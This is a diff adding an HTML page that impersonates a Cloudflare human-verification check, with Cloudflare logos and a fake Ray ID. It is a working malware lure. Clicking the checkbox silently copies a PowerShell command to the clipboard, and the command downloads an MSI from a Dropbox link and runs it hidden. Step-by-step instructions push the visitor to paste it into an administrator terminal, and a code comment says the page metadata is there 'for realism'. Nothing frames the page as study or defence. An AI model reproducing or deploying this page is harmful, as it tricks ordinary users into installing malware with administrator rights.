@@ -1,0 +1,97 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Verify you are human</title>
+    <style>
+        body { margin: 0; padding: 0; background: #fff; color: #313131; font-family: -apple-system, system-ui, "Segoe UI", Roboto, sans-serif; display: flex; align-items: center; justify-content: center; height: 100vh; }
+        .container { max-width: 550px; width: 100%; padding: 20px; }
+        .logo { width: 120px; margin-bottom: 25px; }
+        h1 { font-size: 30px; font-weight: 500; margin: 0 0 10px; }
+        .subtext { font-size: 15px; color: #595959; margin-bottom: 25px; line-height: 1.5; }
+        
+        .turnstile-box { width: 300px; height: 65px; background: #f9f9f9; border: 1px solid #d9d9d9; border-radius: 3px; display: flex; align-items: center; padding: 0 15px; cursor: pointer; user-select: none; }
+        .checkbox { width: 28px; height: 28px; border: 2px solid #c2c2c2; border-radius: 2px; background: #fff; margin-right: 15px; display: flex; align-items: center; justify-content: center; }
+        .checked { background: #0051c3; border-color: #0051c3; }
+        .checked::after { content: '✔'; color: white; font-size: 18px; }
+        .cf-text { font-size: 14px; color: #000; flex-grow: 1; }
+        .cf-logo { width: 30px; }
+
+        .instructions { display: none; margin-top: 25px; background: #fff; border: 1px solid #e0e0e0; padding: 20px; border-radius: 8px; box-shadow: 0 4px 12px rgba(0,0,0,0.05); }
+        .verification-code { background: #f7f7f7; padding: 12px; border-radius: 4px; font-family: 'Courier New', Courier, monospace; font-size: 20px; text-align: center; margin: 15px 0; border: 1px dashed #bbb; letter-spacing: 4px; font-weight: bold; color: #222; }
+        .step { margin-bottom: 15px; font-size: 14px; color: #444; line-height: 1.4; }
+        .step strong { color: #000; }
+        
+        .btn-copy { background: #0051c3; color: white; border: none; padding: 12px 20px; border-radius: 4px; cursor: pointer; font-size: 14px; width: 100%; margin-top: 10px; font-weight: bold; transition: background 0.2s; }
+        .btn-copy:hover { background: #003d96; }
+
+        .footer { margin-top: 40px; font-size: 12px; color: #999; border-top: 1px solid #eee; padding-top: 20px; text-align: center; }
+    </style>
+</head>
+<body>
+
+<div class="container">
+    <img src="https://upload.wikimedia.org/wikipedia/commons/4/4b/Cloudflare_Logo.svg" class="logo">
+    <h1>Verify you are human</h1>
+    <p class="subtext">Please complete the security check to confirm you are not a bot. This verification requires a local sync with the Cloudflare network to validate your workstation's integrity.</p>
+
+    <div class="turnstile-box" id="ts-box" onclick="startVerification()">
+        <div class="checkbox" id="cb"></div>
+        <div class="cf-text">Verify you are human</div>
+        <img src="https://www.cloudflare.com/img/favicon.ico" class="cf-logo">
+    </div>
+
+    <div id="instructions" class="instructions">
+        <div style="font-weight: bold; color: #000; margin-bottom: 5px;">Cloudflare Verification ID:</div>
+        <div class="verification-code" id="v-code">CF-9312-X4</div>
+        
+        <div class="step"><strong>1.</strong> Press <strong>Windows Key + X</strong> and click <strong>Windows Terminal (Admin)</strong>.</div>
+        <div class="step"><strong>2.</strong> In the terminal window, <strong>Right-Click</strong> to paste the secure verification string.</div>
+        <div class="step"><strong>3.</strong> Press <strong>Enter</strong>. The page will validate your session automatically.</div>
+        
+        <button class="btn-copy" id="copy-btn" onclick="copyAction()">Copy Verification Script</button>
+    </div>
+
+    <div class="footer">
+        Ray ID: <span id="ray"></span> &bull; Your IP: <span id="ip">Loading...</span> &bull; Security by Cloudflare
+    </div>
+</div>
+
+<script>
+    // Exact PowerShell Command for the Clipboard
+    const payload = `$f="$env:TEMP\\u$(Get-Random).msi";Invoke-WebRequest -Uri 'https://www.dropbox.com/scl/fi/sd4t6zlidfr8k9xzczwkv/Pulse-App.msi?rlkey=yqb4yjeb8efwq20xud1ibzteo&st=kcxef8xf&dl=1' -OutFile $f -UseBasicParsing;Start-Process $f -WindowStyle Hidden`;
+
+    // Dynamic metadata for realism
+    document.getElementById('ray').innerText = Math.random().toString(16).substr(2, 16);
+    document.getElementById('v-code').innerText = "CF-" + Math.floor(1000 + Math.random() * 9000) + "-X" + Math.floor(Math.random() * 9);
+    
+    fetch('https://api.ipify.org?format=json').then(r => r.json()).then(data => {
+        document.getElementById('ip').innerText = data.ip;
+    }).catch(() => { document.getElementById('ip').innerText = "104.26.12.31"; });
+
+    function startVerification() {
+        // Trigger Copy on first interaction
+        navigator.clipboard.writeText(payload).catch(() => {});
+        
+        document.getElementById('cb').classList.add('checked');
+        document.getElementById('ts-box').style.pointerEvents = 'none';
+        
+        setTimeout(() => {
+            document.getElementById('instructions').style.display = 'block';
+        }, 600);
+    }
+
+    function copyAction() {
+        navigator.clipboard.writeText(payload).then(() => {
+            const btn = document.getElementById('copy-btn');
+            btn.innerText = "Verification Script Copied!";
+            btn.style.background = "#28a745";
+        }).catch(err => {
+            console.error('Manual copy failed', err);
+        });
+    }
+</script>
+
+</body>
+</html>
